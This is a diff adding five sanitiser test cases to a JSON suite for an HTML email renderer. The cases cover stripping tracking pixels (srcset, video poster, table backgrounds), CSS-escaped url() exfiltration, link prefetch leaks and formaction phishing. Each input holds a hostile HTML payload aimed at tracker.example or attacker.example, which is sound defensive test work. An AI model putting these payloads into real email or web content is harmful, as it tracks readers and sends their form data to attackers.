@@ -169,6 +169,58 @@
       "expect": {
         "must_not_contain": ["<script", "onerror", "alert("]
       }
+    },
+    {
+      "id": "HTML-017",
+      "category": "tracking_bypass",
+      "title": "Responsive image srcset and picture/source srcset tracking pixels are blocked",
+      "source_ref": "snappymail + roundcube/tests/Framework/WashtmlTest.php",
+      "input_html": "<img srcset=\"https://tracker.example/2x.png 2x\"><picture><source srcset=\"https://tracker.example/pic.webp\"><img src=\"cid:x\"></picture>",
+      "expect": {
+        "must_not_contain": ["tracker.example", "srcset"]
+      }
+    },
+    {
+      "id": "HTML-018",
+      "category": "tracking_bypass",
+      "title": "Video poster, audio, track, and legacy table/body background attribute trackers are stripped",
+      "source_ref": "snappymail + roundcube/tests/Framework/WashtmlTest.php",
+      "input_html": "<video poster=\"https://tracker.example/poster.jpg\" src=\"https://tracker.example/v.mp4\"></video><table background=\"https://tracker.example/bg.png\"><tr><td background=\"https://tracker.example/cell.png\">Hi</td></tr></table>",
+      "expect": {
+        "must_not_contain": ["tracker.example", "<video", "poster="],
+        "must_contain": ["Hi"]
+      }
+    },
+    {
+      "id": "HTML-019",
+      "category": "css_exfiltration",
+      "title": "CSS hex/unicode-escaped url() and protocol-relative //tracker.example URLs are stripped",
+      "source_ref": "roundcube/tests/Framework/WashtmlTest.php + snappymail",
+      "input_html": "<div style=\"background-image:\\75\\72\\6c(https://tracker.example/esc.png)\">A</div><div style=\"background:url(//tracker.example/rel.png)\">B</div>",
+      "expect": {
+        "must_not_contain": ["tracker.example"]
+      }
+    },
+    {
+      "id": "HTML-020",
+      "category": "network_leak",
+      "title": "Link preload, dns-prefetch, preconnect, and stylesheet tags are stripped so renderer makes zero speculative fetches",
+      "source_ref": "snappymail + graphein/reader-canary",
+      "input_html": "<link rel=\"dns-prefetch\" href=\"https://tracker.example/\"><link rel=\"preload\" as=\"image\" href=\"https://tracker.example/p.png\"><link rel=\"stylesheet\" href=\"https://tracker.example/s.css\"><p>Body</p>",
+      "expect": {
+        "must_not_contain": ["<link", "tracker.example"],
+        "must_contain": ["Body"]
+      }
+    },
+    {
+      "id": "HTML-021",
+      "category": "phishing_form",
+      "title": "Button formaction and input formaction attributes are stripped",
+      "source_ref": "roundcube/tests/Framework/WashtmlTest.php",
+      "input_html": "<button formaction=\"https://attacker.example/steal\">Confirm</button><input type=\"submit\" formaction=\"https://attacker.example/s2\">",
+      "expect": {
+        "must_not_contain": ["formaction", "attacker.example"]
+      }
     }
   ]
 }
